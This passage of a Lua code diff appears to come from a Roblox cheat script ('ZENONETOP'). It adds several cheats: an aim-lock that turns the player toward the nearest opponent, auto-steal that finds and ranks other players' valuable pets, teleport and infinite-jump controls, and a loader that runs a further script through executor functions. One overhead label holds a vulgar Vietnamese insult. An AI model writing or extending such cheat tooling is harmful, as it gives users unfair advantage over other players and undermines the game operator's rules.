+	local keyBtn = mkBtn("PHIM TP: [" .. tostring(TP.key):gsub("Enum.KeyCode.", "") .. "]", 270, Color3.fromRGB(40, 40, 55), function() end)
+	keyBtn.MouseButton1Click:Connect(function()
+ keyBtn.Text = "Nhan phim..."
+ local conn
+ conn = UIS.InputBegan:Connect(function(input, gp)
+ if gp or input.UserInputType ~= Enum.UserInputType.Keyboard then return end
+ TP.key = input.KeyCode
+ keyBtn.Text = "PHIM TP: [" .. input.KeyCode.Name .. "]"
+ conn:Disconnect()
+ end)
+	end)
+end
+
+-- Center TP button when 2 points saved
+do
+	local tpg = Instance.new("ScreenGui")
+	tpg.Name = "ZenonetopCenterTP"
+	tpg.ResetOnSpawn = false
+	tpg.IgnoreGuiInset = true
+	tpg.DisplayOrder = 1002
+	tpg.Parent = PlayerGui
+	local btn = Instance.new("TextButton")
+	btn.Name = "CenterTP"
+	btn.Size = UDim2.new(0, 160, 0, 40)
+	btn.Position = UDim2.new(0.5, -80, 1, -120)
+	btn.BackgroundColor3 = Color3.fromRGB(30, 30, 45)
+	btn.Text = "TP"
+	btn.TextColor3 = Color3.new(1, 1, 1)
+	btn.Font = Enum.Font.GothamBlack
+	btn.TextSize = 14
+	btn.Visible = false
+	btn.Parent = tpg
+	Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 12)
+	local bst = Instance.new("UIStroke", btn)
+	bst.Color = Color3.fromRGB(140, 100, 255)
+	btn.MouseButton1Click:Connect(runPanelTP)
+	function _G.ZenonetopRefreshTPBtn()
+ local has = TP.base ~= nil or TP.pet ~= nil
+ btn.Visible = has
+ local kn = tostring(TP.key):gsub("Enum.KeyCode.", "")
+ if TP.base and TP.pet then
+ btn.Text = "TP [" .. kn .. "]"
+ elseif TP.base or TP.pet then
+ btn.Text = "TP 1pt [" .. kn .. "]"
+ else
+ btn.Visible = false
+ end
+	end
+end
+
+UIS.InputBegan:Connect(function(input, gp)
+	if gp then return end
+	if input.KeyCode == TP.key then
+ runPanelTP()
+	end
+end)
+
+
+----------------------------------------------------------------
+-- BODY LOCK (full ZENONETOP Clean / BloodHounds)
+----------------------------------------------------------------
+local bodyLockEnabled = false
+local bodyLockRange = 20
+local _bodyLockConn = nil
+local _blSuppressCount = 0
+
+function bodyLockCombatActive()
+	return (_G.AceNormalAimbotOn == true)
+ or (_G.AceAntiBypassAimbotOn == true)
+ or (_G.AceAntiDesyncAimbotOn == true)
+ or (St and St.toolAim == true and _G._VisToolAimActive == true)
+end
+
+function getClosestTargetBody()
+	local char = LP.Character
+	if not char then return nil end
+	local root = char:FindFirstChild("HumanoidRootPart")
+	if not root then return nil end
+	local closest, minDist = nil, math.huge
+	for _, plr in ipairs(Players:GetPlayers()) do
+ if plr ~= LP and plr.Character then
+ local tRoot = plr.Character:FindFirstChild("HumanoidRootPart")
+ local hum = plr.Character:FindFirstChildOfClass("Humanoid")
+ if tRoot and hum and hum.Health > 0 then
+ local dist = (tRoot.Position - root.Position).Magnitude
+ if dist < minDist then
+ minDist = dist
+ closest = tRoot
+ end
+ end
+ end
+	end
+	return closest
+end
+
+-- Clean / BloodHounds body lock tick (predict + angular velocity)
+function _bodyLockTick()
+	local char = LP.Character
+	if not char then return end
+	local root = char:FindFirstChild("HumanoidRootPart")
+	if not root then return end
+	local hum = char:FindFirstChildOfClass("Humanoid")
+	if not hum then return end
+	local target = getClosestTargetBody()
+	if not target then
+ if not hum.AutoRotate then hum.AutoRotate = true end
+ return
+	end
+	local range = tonumber(bodyLockRange) or (type(St)=="table" and tonumber(St.bodyLockRange)) or 20
+	local dist = (target.Position - root.Position).Magnitude
+	if dist > range then
+ if not hum.AutoRotate then hum.AutoRotate = true end
+ return
+	end
+	if hum.AutoRotate then hum.AutoRotate = false end
+	local targetVel = target.AssemblyLinearVelocity
+	local speed3 = targetVel.Magnitude
+	local predictTime = math.clamp(speed3 / 80, 0.08, 0.35)
+	local predictedPos = target.Position + targetVel * predictTime
+	local targetHead = target.Parent and target.Parent:FindFirstChild("Head")
+	local targetHeight = targetHead and targetHead.Position.Y or target.Position.Y
+	local myHeight = root.Position.Y + (hum.HipHeight or 0)
+	local heightDiff = targetHeight - myHeight
+	local verticalCorrection = math.clamp(heightDiff * 0.15, -1.5, 1.5)
+	local flatTarget = Vector3.new(predictedPos.X, root.Position.Y + verticalCorrection, predictedPos.Z)
+	local toPredict = flatTarget - root.Position
+	if toPredict.Magnitude > 0.1 then
+ local goalCF = CFrame.lookAt(root.Position, flatTarget)
+ local diffCF = root.CFrame:Inverse() * goalCF
+ local _, ry, _ = diffCF:ToEulerAnglesXYZ()
+ ry = math.clamp(ry, -2.5, 2.5)
+ root.AssemblyAngularVelocity = root.CFrame:VectorToWorldSpace(Vector3.new(0, ry * 42, 0))
+	end
+end
+
+function startBodyLock()
+	if _bodyLockConn then
+ pcall(function() _bodyLockConn:Disconnect() end)
+ _bodyLockConn = nil
+	end
+	bodyLockEnabled = true
+	if type(St) == "table" then St.bodyLock = true end
+	local RS_ = RS or RunService or game:GetService("RunService")
+	_bodyLockConn = RS_.RenderStepped:Connect(function()
+ if not bodyLockEnabled then return end
+ if (_blSuppressCount or 0) > 0 then return end
+ _bodyLockTick()
+	end)
+end
+
+function stopBodyLock()
+	if _bodyLockConn then
+ pcall(function() _bodyLockConn:Disconnect() end)
+ _bodyLockConn = nil
+	end
+	bodyLockEnabled = false
+	if type(St) == "table" then St.bodyLock = false end
+	local c = LP.Character
+	local root = c and c:FindFirstChild("HumanoidRootPart")
+	if root then
+ root.AssemblyAngularVelocity = Vector3.zero
+ root.AssemblyLinearVelocity = Vector3.new(root.AssemblyLinearVelocity.X, -0.1, root.AssemblyLinearVelocity.Z)
+	end
+	local hum2 = c and c:FindFirstChildOfClass("Humanoid")
+	if hum2 then hum2.AutoRotate = true end
+end
+
+-- Clean suppress (auto left/right / bat can pause lock)
+function _suppressBodyLock()
+	_blSuppressCount = (_blSuppressCount or 0) + 1
+	if _blSuppressCount == 1 and bodyLockEnabled then
+ _blWasEnabled = true
+ -- only disconnect loop, keep bodyLockEnabled true for restore
+ if _bodyLockConn then
+ pcall(function() _bodyLockConn:Disconnect() end)
+ _bodyLockConn = nil
+ end
+ if bodyLockSetVisual then pcall(bodyLockSetVisual, false) end
+ if _blRestoreTimer then
+ pcall(task.cancel, _blRestoreTimer)
+ _blRestoreTimer = nil
+ end
+ _blSmoothRestore = false
+	end
+end
+
+function _unsuppressBodyLock(delayed)
+	if (_blSuppressCount or 0) > 0 then
+ _blSuppressCount = _blSuppressCount - 1
+	end
+	if _blSuppressCount == 0 and _blWasEnabled then
+ _blWasEnabled = false
+ local function restore()
+ if bodyLockEnabled then
+ _blSmoothRestore = true
+ startBodyLock()
+ if bodyLockSetVisual then pcall(bodyLockSetVisual, true) end
+ task.delay(0.5, function() _blSmoothRestore = false end)
+ end
+ _blRestoreTimer = nil
+ end
+ if delayed then
+ _blRestoreTimer = task.delay(1, restore)
+ else
+ restore()
+ end
+	end
+end
+
+function setBodyLock(on)
+	if on then startBodyLock() else stopBodyLock() end
+	pcall(function() if saveCfg then saveCfg() end end)
+end
+
+-- sync range from config when set
+function setBodyLockRange(v)
+	v = math.clamp(tonumber(v) or 20, 5, 100)
+	bodyLockRange = v
+	St.bodyLockRange = v
+	saveCfg()
+end
+
+
+----------------------------------------------------------------
+-- UI: Panel tab + Auto Steal + InfJump mode on existing pages
+----------------------------------------------------------------
+task.defer(function()
+	-- Auto steal on Player page
+	if not pagePlayer then warn("[ZENONETOP] pagePlayer nil") return end
+	section(pagePlayer, "* — AUTO STEAL", 20)
+	local function safeSetAS(on)
+ if type(setAutoSteal) == "function" then
+ setAutoSteal(on)
+ else
+ St.autoSteal = on and true or false
+ end
+	end
+	toggleNamed(pagePlayer, "Auto Steal", St.autoSteal == true, safeSetAS, 21, "autoSteal")
+	-- ver modes
+	local verRow = row(pagePlayer, 36, 22)
+	local vl = Instance.new("TextLabel")
+	vl.Size = UDim2.new(0.35, 0, 1, 0)
+	vl.Position = UDim2.new(0, 10, 0, 0)
+	vl.BackgroundTransparency = 1
+	vl.Text = "Version"
+	vl.TextColor3 = C.text
+	vl.TextSize = 12
+	vl.Font = Enum.Font.Gotham
+	vl.TextXAlignment = Enum.TextXAlignment.Left
+	vl.Parent = verRow
+	for i, name in ipairs({"V1", "V2", "V3"}) do
+ local b = Instance.new("TextButton")
+ b.Size = UDim2.new(0, 40, 0, 26)
+ b.Position = UDim2.new(1, -140 + (i - 1) * 44, 0.5, -13)
+ b.BackgroundColor3 = (St.stealVer == name) and C.accent or C.box
+ b.Text = name
+ b.TextColor3 = (St.stealVer == name) and Color3.fromRGB(30, 20, 30) or C.text
+ b.TextSize = 11
+ b.Font = Enum.Font.GothamBold
+ b.AutoButtonColor = false
+ b.Active = true
+ b.ZIndex = 40
+ b.Parent = verRow
+ Instance.new("UICorner", b).CornerRadius = UDim.new(0, 7)
+ local function pickVer()
+ St.stealVer = name
+ for _, ch in ipairs(verRow:GetChildren()) do
+ if ch:IsA("TextButton") then
+ local on = ch.Text == St.stealVer
+ ch.BackgroundColor3 = on and C.accent or C.box
+ ch.TextColor3 = on and Color3.fromRGB(30, 20, 30) or C.text
+ end
+ end
+ -- apply mode immediately (fix non-responsive V1/V2/V3)
+ selectedStealMode = (name == "V1") and "Normal" or "Semi"
+ if name == "V2" then autoStealV2Version = "V1" end
+ if name == "V3" then autoStealV2Version = "V2" end
+ if name == "V1" then selectedStealMode = "Normal" end
+ autoStealRadius = tonumber(St.stealRadius) or 60
+ if type(setAutoSteal) == "function" and St.autoSteal then
+ pcall(function() setAutoSteal(true) end)
+ elseif _G.ZenonetopSyncAutoSteal then
+ pcall(_G.ZenonetopSyncAutoSteal)
+ end
+ pcall(saveCfg)
+ end
+ b.MouseButton1Click:Connect(pickVer)
+ b.Activated:Connect(pickVer)
+	end
+	toggleNamed(pagePlayer, "Pause (chi khi ON)", St.stealPause == true, function(on)
+ St.stealPause = on and true or false
+ _G.ZenonetopStealPause = St.stealPause
+ if _G.ZenonetopSyncAutoSteal then pcall(_G.ZenonetopSyncAutoSteal) end
+ saveCfg()
+	end, 23, "stealPause")
+	-- radius box
+	local rr = row(pagePlayer, 36, 24)
+	local rl = Instance.new("TextLabel")
+	rl.Size = UDim2.new(0.5, 0, 1, 0)
+	rl.Position = UDim2.new(0, 10, 0, 0)
+	rl.BackgroundTransparency = 1
+	rl.Text = "Steal Radius"
+	rl.TextColor3 = C.text
+	rl.TextSize = 12
+	rl.Font = Enum.Font.Gotham
+	rl.TextXAlignment = Enum.TextXAlignment.Left
+	rl.Parent = rr
+	numBox(rr, UDim2.new(1, -70, 0.5, -12), 56, St.stealRadius, function(v)
+ St.stealRadius = v
+ saveCfg()
+	end)
+	-- force scroll size so AUTO STEAL is visible
+	pcall(function()
+ local lay = pagePlayer:FindFirstChildOfClass("UIListLayout")
+ if lay then
+ pagePlayer.CanvasSize = UDim2.new(0, 0, 0, lay.AbsoluteContentSize.Y + 40)
+ end
+	end)
+
+	-- InfJump mode row near inf jump if exists
+	section(pagePlayer, "* — INF JUMP MODE", 217)
+	local ij = row(pagePlayer, 36, 218)
+	for i, name in ipairs({"hold", "manual"}) do
+ local b = Instance.new("TextButton")
+ b.Size = UDim2.new(0, 70, 0, 26)
+ b.Position = UDim2.new(0, 12 + (i - 1) * 80, 0.5, -13)
+ b.BackgroundColor3 = (St.infJumpMode == name) and C.accent or C.box
+ b.Text = name
+ b.TextColor3 = (St.infJumpMode == name) and Color3.fromRGB(30, 20, 30) or C.text
+ b.TextSize = 11
+ b.Font = Enum.Font.GothamBold
+ b.Parent = ij
+ Instance.new("UICorner", b).CornerRadius = UDim.new(0, 7)
+ b.MouseButton1Click:Connect(function()
+ setInfJumpMode(name)
+ for _, ch in ipairs(ij:GetChildren()) do
+ if ch:IsA("TextButton") then
+ local on = ch.Text == St.infJumpMode
+ ch.BackgroundColor3 = on and C.accent or C.box
+ ch.TextColor3 = on and Color3.fromRGB(30, 20, 30) or C.text
+ end
+ end
+ end)
+	end
+
+	setTab("Panel")
+end)
+
+print("[ZENONETOP Ext] Panel TP | AutoSteal V1/V2 + bar | InfJump hold/manual | ToolAim ON")
+
+
+
+-- ============================================================
+-- TP TO BEST (Chilli style) — equip carpet + TP best brainrot
+-- ============================================================
+function parseGenValue(text)
+	if not text then return 0 end
+	text = tostring(text):gsub(",", ""):gsub("%s", ""):upper()
+	-- $5M/s $1.2B 850M 7M/S 14.8B
+	local best = 0
+	for num, suffix in text:gmatch("([%d%.]+)([KMBTQA]?)") do
+ local n = tonumber(num)
+ if n then
+ local mul = 1
+ if suffix == "K" then mul = 1e3
+ elseif suffix == "M" then mul = 1e6
+ elseif suffix == "B" then mul = 1e9
+ elseif suffix == "T" then mul = 1e12
+ elseif suffix == "Q" or suffix == "QA" then mul = 1e15
+ end
+ local v = n * mul
+ if v > best then best = v end
+ end
+	end
+	return best
+end
+
+function isStealAction(prompt)
+	if not prompt or not prompt:IsA("ProximityPrompt") then return false end
+	local act = tostring(prompt.ActionText or ""):lower()
+	local obj = tostring(prompt.ObjectText or ""):lower()
+	-- EN + ES + VI (Steal)
+	if act:find("steal") or act:find("robar") or act:find("steal") or act:find("steal")
+ or act:find("grab") or act:find("take") then
+ return true
+	end
+	if obj:find("steal") or obj:find("steal") or obj:find("steal") or obj:find("robar") then
+ return true
+	end
+	-- unicode normalize fallback
+	local actRaw = tostring(prompt.ActionText or "")
+	if actRaw:find("uop") or actRaw:find("Steal") or actRaw:find("steal") then return true end
+	return false
+end
+
+function isOwnPlot(plot)
+	if not plot then return false end
+	local sign = plot:FindFirstChild("PlotSign") or plot:FindFirstChild("Sign")
+	if sign then
+ for _, d in ipairs(sign:GetDescendants()) do
+ if d:IsA("BillboardGui") and (d.Name:lower():find("your") or d.Enabled) then
+ if d.Name:lower():find("your") or d.Name:lower():find("base") then
+ -- check owner attribute
+ end
+ end
+ end
+	end
+	-- attribute / string value owner
+	local ok, owner = pcall(function()
+ return plot:GetAttribute("Owner") or plot:GetAttribute("OwnerId")
+	end)
+	if ok and owner and tostring(owner) == tostring(LP.UserId) then return true end
+	local ok2, ownerName = pcall(function()
+ return plot:GetAttribute("OwnerName")
+	end)
+	if ok2 and ownerName and tostring(ownerName) == LP.Name then return true end
+	-- YourBase billboard
+	for _, d in ipairs(plot:GetDescendants()) do
+ if d:IsA("BillboardGui") and d.Name == "YourBase" and d.Enabled then
+ return true
+ end
+	end
+	return false
+end
+
+function findBestBrainrot()
+	local roots = {}
+	for _, name in ipairs({"Plots", "plots", "Bases", "Animals", "Pets", "Map"}) do
+ local f = workspace:FindFirstChild(name)
+ if f then table.insert(roots, f) end
+	end
+	if #roots == 0 then table.insert(roots, workspace) end
+
+	local bestPrompt, bestVal, bestPart = nil, -1, nil
+	local function consider(d)
+ if not d:IsA("ProximityPrompt") then return end
+ if not isStealAction(d) then return end
+ if d.Enabled == false then return end
+ -- skip own character
+ if LP.Character and d:IsDescendantOf(LP.Character) then return end
+ local part = d.Parent
+ if not part then return end
+ -- climb out of own plot
+ local plot = d
+ for _ = 1, 8 do
+ if not plot.Parent or plot.Parent == workspace then break end
+ plot = plot.Parent
+ if isOwnPlot(plot) then return end
+ end
+ local basePart = part:IsA("BasePart") and part
+ or (part:IsA("Model") and part:FindFirstChildWhichIsA("BasePart", true))
+ or part:FindFirstAncestorWhichIsA("BasePart")
+ if not basePart then return end
+ local val = 0
+ local searchRoot = part:IsA("Model") and part or part.Parent
+ if searchRoot then
+ for _, lab in ipairs(searchRoot:GetDescendants()) do
+ if lab:IsA("TextLabel") or lab:IsA("TextButton") then
+ local t = lab.Text or ""
+ if t:find("%$") or t:find("/s") or t:find("/S") or t:upper():find("[KMBT]") then
+ local v = parseGenValue(t)
+ if v > val then val = v end
+ end
+ end
+ end
+ end
+ local v2 = parseGenValue(d.ObjectText)
+ if v2 > val then val = v2 end
+ -- BillboardGui near prompt
+ for _, bb in ipairs(workspace:GetDescendants()) do
+ if bb:IsA("BillboardGui") and bb.Adornee then
+ local okd, dist = pcall(function()
+ return (bb.Adornee.Position - basePart.Position).Magnitude
+ end)
+ if okd and dist and dist < 12 then
+ for _, lab in ipairs(bb:GetDescendants()) do
+ if lab:IsA("TextLabel") then
+ local v = parseGenValue(lab.Text)
+ if v > val then val = v end
+ end
+ end
+ end
+ end
+ end
+ if val > bestVal or (val == bestVal and bestVal < 0) then
+ bestVal = val
+ bestPrompt = d
+ bestPart = basePart
+ elseif bestPrompt == nil then
+ bestVal = val
+ bestPrompt = d
+ bestPart = basePart
+ end
+	end
+
+	for _, root in ipairs(roots) do
+ if root == workspace then
+ -- limit scan
+ for _, d in ipairs(workspace:GetDescendants()) do
+ if d:IsA("ProximityPrompt") then consider(d) end
+ end
+ else
+ for _, plot in ipairs(root:GetChildren()) do
+ if not isOwnPlot(plot) then
+ for _, d in ipairs(plot:GetDescendants()) do
+ consider(d)
+ end
+ end
+ end
+ end
+	end
+	return bestPart, bestVal, bestPrompt
+end
+
+function equipFlyingCarpet(char)
+	char = char or LP.Character
+	if not char then return false end
+	local hum = char:FindFirstChildOfClass("Humanoid")
+	if not hum then return false end
+	local names = {
+ "Flying Carpet", "Carpet", "Cloud", "Witch's Broom",
+ "Magic Carpet", "Fly Carpet", "FlyingCarpet",
+	}
+	for _, n in ipairs(names) do
+ local g = char:FindFirstChild(n) or LP.Backpack:FindFirstChild(n)
+ if g and g:IsA("Tool") then
+ pcall(function() hum:EquipTool(g) end)
+ return true
+ end
+	end
+	-- fuzzy
+	for _, t in ipairs(LP.Backpack:GetChildren()) do
+ if t:IsA("Tool") then
+ local ln = t.Name:lower()
+ if ln:find("carpet") or ln:find("broom") or ln:find("cloud") or ln:find("fly") then
+ pcall(function() hum:EquipTool(t) end)
+ return true
+ end
+ end
+	end
+	for _, t in ipairs(char:GetChildren()) do
+ if t:IsA("Tool") then
+ local ln = t.Name:lower()
+ if ln:find("carpet") or ln:find("broom") or ln:find("cloud") then
+ return true
+ end
+ end
+	end
+	return false
+end
+
+local tpBestBusy = false
+function tpToBestChilli()
+	-- removed per request
+end
+_G.ZenonetopTpToBest = tpToBestChilli
+
+-- UI: button on Panel + mobile + keybind
+St.keys.TpBest = St.keys.TpBest or Enum.KeyCode.B
+
+task.defer(function()
+	local pagePanel = pages and pages["Panel"]
+	if pagePanel then
+ section(pagePanel, "* — PANEL TP", 10)
+ -- TP BEST removed
+	-- actionBtn panel removed
+ local info = row(pagePanel, 44, 12)
+ local t = Instance.new("TextLabel")
+ t.Size = UDim2.new(1, -10, 1, 0)
+ t.Position = UDim2.new(0, 6, 0, 0)
+ t.BackgroundTransparency = 1
+ t.Text = "Infinite Jump Hold/Manual — BloodHounds"
+ t.TextColor3 = C.textDim
+ t.TextSize = 10
+ t.Font = Enum.Font.Gotham
+ t.TextXAlignment = Enum.TextXAlignment.Left
+ t.Parent = info
+	end
+	-- also on Player for easy test
+	if pagePlayer then
+ section(pagePlayer, "* — INFINITE JUMP", 40)
+ -- TP BEST removed
+	end
+end)
+
+-- Mobile external button
+task.defer(function()
+	local g = Instance.new("ScreenGui")
+	g.Name = "ZenonetopTpBestBtn"
+	g.Enabled = false -- removed TP BEST
+	g.ResetOnSpawn = false
+	g.IgnoreGuiInset = true
+	g.DisplayOrder = 1003
+	g.Parent = PlayerGui
+	local b = Instance.new("TextButton")
+	b.Size = UDim2.new(0, 110, 0, 36)
+	b.Position = UDim2.new(0.5, -55, 0, 12)
+	b.BackgroundColor3 = Color3.fromRGB(20, 40, 30)
+	b.Text = "INF JUMP"
+	b.TextColor3 = Color3.fromRGB(120, 255, 160)
+	b.Font = Enum.Font.GothamBlack
+	b.TextSize = 13
+	b.Parent = g
+	Instance.new("UICorner", b).CornerRadius = UDim.new(0, 10)
+	local s = Instance.new("UIStroke", b)
+	s.Color = Color3.fromRGB(80, 220, 120)
+	s.Thickness = 1.5
+	b.MouseButton1Click:Connect(tpToBestChilli)
+	-- drag
+	do
+ local dragging, dragStart, startPos, moved
+ b.InputBegan:Connect(function(input)
+ if St.guiLock then return end
+ if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+ dragging = true
+ moved = false
+ dragStart = input.Position
+ startPos = b.Position
+ input.Changed:Connect(function()
+ if input.UserInputState == Enum.UserInputState.End then dragging = false end
+ end)
+ end
+ end)
+ UIS.InputChanged:Connect(function(input)
+ if not dragging or St.guiLock then return end
+ if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+ local d = input.Position - dragStart
+ if math.abs(d.X) > 4 or math.abs(d.Y) > 4 then moved = true end
+ if moved then
+ b.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+ end
+ end
+ end)
+	end
+end)
+
+-- TP Best keybind removed
+
+
+
+----------------------------------------------------------------
+-- OVERHEAD: real speed + discord (from ZENONETOP)
+----------------------------------------------------------------
+local overheadGui, overheadSpeedLabel
+function setupOverheadInfo(char)
+	char = char or LP.Character
+	if not char then return end
+	local head = char:FindFirstChild("Head") or char:WaitForChild("Head", 5)
+	if not head then
+ -- fallback HRP
+ head = char:FindFirstChild("HumanoidRootPart")
+ if not head then return end
+	end
+	pcall(function()
+ local old = head:FindFirstChild("ZenonetopOverheadInfo")
+ if old then old:Destroy() end
+	end)
+	if overheadGui then pcall(function() overheadGui:Destroy() end) end
+	overheadGui = Instance.new("BillboardGui")
+	overheadGui.Name = "ZenonetopOverheadInfo"
+	overheadGui.Size = UDim2.new(0, 300, 0, 96)
+	overheadGui.StudsOffset = Vector3.new(0, 2.8, 0)
+	overheadGui.AlwaysOnTop = true
+	overheadGui.MaxDistance = 200
+	overheadGui.LightInfluence = 0
+	overheadGui.Adornee = head
+	overheadGui.Parent = head
+	local titleLbl = Instance.new("TextLabel")
+	titleLbl.Size = UDim2.new(1, 0, 0, 22)
+	titleLbl.Position = UDim2.new(0, 0, 0, 0)
+	titleLbl.BackgroundTransparency = 1
+	titleLbl.Text = "Free Sell La Tuat Ngu Lon"
+	titleLbl.TextColor3 = Color3.fromRGB(255, 220, 100)
+	titleLbl.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+	titleLbl.TextStrokeTransparency = 0
+	titleLbl.Font = Enum.Font.Bangers
+	titleLbl.TextSize = 17
+	titleLbl.Parent = overheadGui
+	local discordLbl = Instance.new("TextLabel")
+	discordLbl.Size = UDim2.new(1, 0, 0, 20)
+	discordLbl.Position = UDim2.new(0, 0, 0, 22)
+	discordLbl.BackgroundTransparency = 1
+	discordLbl.Text = ""
+	discordLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+	discordLbl.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+	discordLbl.TextStrokeTransparency = 0
+	discordLbl.Font = Enum.Font.Bangers
+	discordLbl.TextSize = 16
+	discordLbl.Parent = overheadGui
+	overheadSpeedLabel = Instance.new("TextLabel")
+	overheadSpeedLabel.Size = UDim2.new(1, 0, 0, 22)
+	overheadSpeedLabel.Position = UDim2.new(0, 0, 0, 44)
+	overheadSpeedLabel.BackgroundTransparency = 1
+	overheadSpeedLabel.Text = "Speed: 0.0"
+	overheadSpeedLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+	overheadSpeedLabel.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+	overheadSpeedLabel.TextStrokeTransparency = 0
+	overheadSpeedLabel.Font = Enum.Font.Bangers
+	overheadSpeedLabel.TextSize = 18
+	overheadSpeedLabel.Parent = overheadGui
+end
+if not _G._VisOverheadLoop then
+	_G._VisOverheadLoop = true
+	LP.CharacterAdded:Connect(function(ch)
+ task.wait(0.5)
+ setupOverheadInfo(ch)
+	end)
+	if LP.Character then task.defer(function() setupOverheadInfo(LP.Character) end) end
+	RS.RenderStepped:Connect(function()
+ if not overheadSpeedLabel then return end
+ local char = LP.Character
+ local root = char and char:FindFirstChild("HumanoidRootPart")
+ if not root then return end
+ local v = root.AssemblyLinearVelocity
+ local actual = Vector3.new(v.X, 0, v.Z).Magnitude
+ local target = 0
+ pcall(function() target = getActiveMoveSpeed() end)
+ if St.speedOn and target > 0 then
+ overheadSpeedLabel.Text = string.format("Speed: %.0f (%.0f)", target, actual)
+ else
+ overheadSpeedLabel.Text = string.format("Speed: %.1f", actual)
+ end
+	end)
+end
+
+
+print("[ZENONETOP] TP TO BEST (Chilli) ready | key B | nut TP BEST")
+
+
+
+-- ============================================================
+-- LOAD FULL VIS AUTO STEAL (V1 / Semi V1-V2 / V3)
+-- ============================================================
+_G.ZenonetopStealPause = (St.stealPause == true)
+task.spawn(function()
+	local src
+	pcall(function()
+ if readfile and isfile and isfile("Zenonetop_Auto_Steal_Embedded.lua") then
+ src = readfile("Zenonetop_Auto_Steal_Embedded.lua")
+ end
+	end)
+	-- fallback: try workspace artifact path won't work in-game; embed minimal wire
+	if not src then
+ -- Use already-defined setAutoSteal in this file; boost by calling Vis setups if present
+ warn("[Vis] AutoSteal embed not found via readfile — using internal + global hooks")
+	else
+ local fn, err = loadstring(src)
+ if fn then
+ pcall(fn)
+ print("[Vis] AutoSteal full loaded")
+ else
+ warn("[Vis] AutoSteal load err", err)
+ end
+	end
+	-- Wire toggles to Ace sync
+	local function syncSteal()
+ _G.ZenonetopStealPause = (St.stealPause == true)
+ autoStealEnabled = St.autoSteal == true
+ _G.autoStealEnabled = autoStealEnabled
+ if St.stealVer == "V1" then
+ selectedStealMode = "Normal"
+ elseif St.stealVer == "V2" then
+ selectedStealMode = "Semi"
+ autoStealV2Version = "V1"
+ elseif St.stealVer == "V3" then
+ selectedStealMode = "Semi"
+ autoStealV2Version = "V2"
+ end
+ autoStealRadius = tonumber(St.stealRadius) or 60
+ autoStealV1PausePercent = tonumber(St.stealPausePct) or 75
+ if _G.__AceSetupNormalAutoSteal then pcall(_G.__AceSetupNormalAutoSteal) end
+ if _G.__AceSetupSemiAutoSteal then pcall(_G.__AceSetupSemiAutoSteal) end
+ if autoStealEnabled then
+ if selectedStealMode == "Normal" or selectedStealMode == "V1" then
+ if _G.AceNormalAutoStealStart then pcall(_G.AceNormalAutoStealStart) end
+ else
+ if _G.AceSemiAutoStealStart then pcall(_G.AceSemiAutoStealStart) end
+ end
+ else
+ if _G.AceNormalAutoStealStop then pcall(_G.AceNormalAutoStealStop) end
+ if _G.AceSemiAutoStealStop then pcall(_G.AceSemiAutoStealStop) end
+ end
+ if _G.AceAutoStealSync then pcall(_G.AceAutoStealSync) end
+	end
+	_G.ZenonetopSyncAutoSteal = syncSteal
+	-- override setAutoSteal (giữ bar + refresh nút mobile)
+	local _oldSet = setAutoSteal
+	setAutoSteal = function(on)
+ St.autoSteal = on and true or false
+ autoStealEnabled = St.autoSteal
+ if St.autoSteal then
+ if type(startAutoSteal) == "function" then pcall(startAutoSteal) end
+ else
+ if type(stopAutoSteal) == "function" then pcall(stopAutoSteal) end
+ end
+ syncSteal()
+ if _G.ZenonetopRefreshStealBtn then pcall(_G.ZenonetopRefreshStealBtn) end
+ if ToggleRefs and ToggleRefs.autoSteal and ToggleRefs.autoSteal.setVisual then
+ pcall(ToggleRefs.autoSteal.setVisual, St.autoSteal == true)
+ end
+ saveCfg()
+	end
+end)
+
+-- Wallpaper list (ZENONETOP style)
+local VIS_WALLS = {
+	-- Empire BG only
+	"rbxassetid://126832513729779","rbxassetid://81347949983999","rbxassetid://76940707345653",
+	"rbxassetid://100648743625857","rbxassetid://73857705647948","rbxassetid://86237559415852",
+	"rbxassetid://81474116937197","rbxassetid://86668822094069","rbxassetid://108384375206363",
+	"rbxassetid://86791880986403","rbxassetid://126414648469223",
+}
+St.wallIndex = math.clamp(tonumber(St.wallIndex) or 1, 1, math.max(1, #VIS_WALLS))
+task.defer(function()
+	if not pageSet then return end
+	section(pageSet, "* — WALLPAPER", 25)
+	local wr = row(pageSet, 40, 28)
+	local img = Instance.new("ImageLabel")
+	img.Size = UDim2.new(0, 56, 0, 32)
+	img.Position = UDim2.new(0, 8, 0.5, -16)
+	img.BackgroundColor3 = C.box
+	img.ScaleType = Enum.ScaleType.Crop
+	img.Image = VIS_WALLS[St.wallIndex] or VIS_WALLS[1]
+	img.ZIndex = 2
+	img.Parent = wr
+	Instance.new("UICorner", img).CornerRadius = UDim.new(0, 6)
+	local idxLbl = Instance.new("TextLabel")
+	idxLbl.Size = UDim2.new(0, 48, 0, 20)
+	idxLbl.Position = UDim2.new(0, 70, 0.5, -10)
+	idxLbl.BackgroundTransparency = 1
+	idxLbl.Text = "#" .. tostring(St.wallIndex) .. "/" .. tostring(#VIS_WALLS)
+	idxLbl.TextColor3 = C.textDim
+	idxLbl.Font = Enum.Font.GothamBold
+	idxLbl.TextSize = 11
+	idxLbl.ZIndex = 2
+	idxLbl.Parent = wr
+	local function applyWall()
+ local n = #VIS_WALLS
+ if n < 1 then return end
+ St.wallIndex = ((tonumber(St.wallIndex) or 1) - 1) % n + 1
+ local asset = VIS_WALLS[St.wallIndex]
+ img.Image = asset
+ idxLbl.Text = "#" .. tostring(St.wallIndex) .. "/" .. tostring(n)
+ local bg = Main:FindFirstChild("WallBG")
+ if not bg then
+ bg = Instance.new("ImageLabel")
+ bg.Name = "WallBG"
+ bg.Size = UDim2.new(1, 0, 1, 0)
+ bg.Position = UDim2.new(0, 0, 0, 0)
+ bg.BackgroundTransparency = 1
+ bg.ScaleType = Enum.ScaleType.Crop
+ bg.ZIndex = 0
+ bg.Active = false
+ bg.Selectable = false
+ bg.ZIndex = 0
+ bg.Parent = Main
+ -- dim overlay for deeper look while keeping UI clickable
+ local dim = Instance.new("Frame")
+ dim.Name = "WallDim"
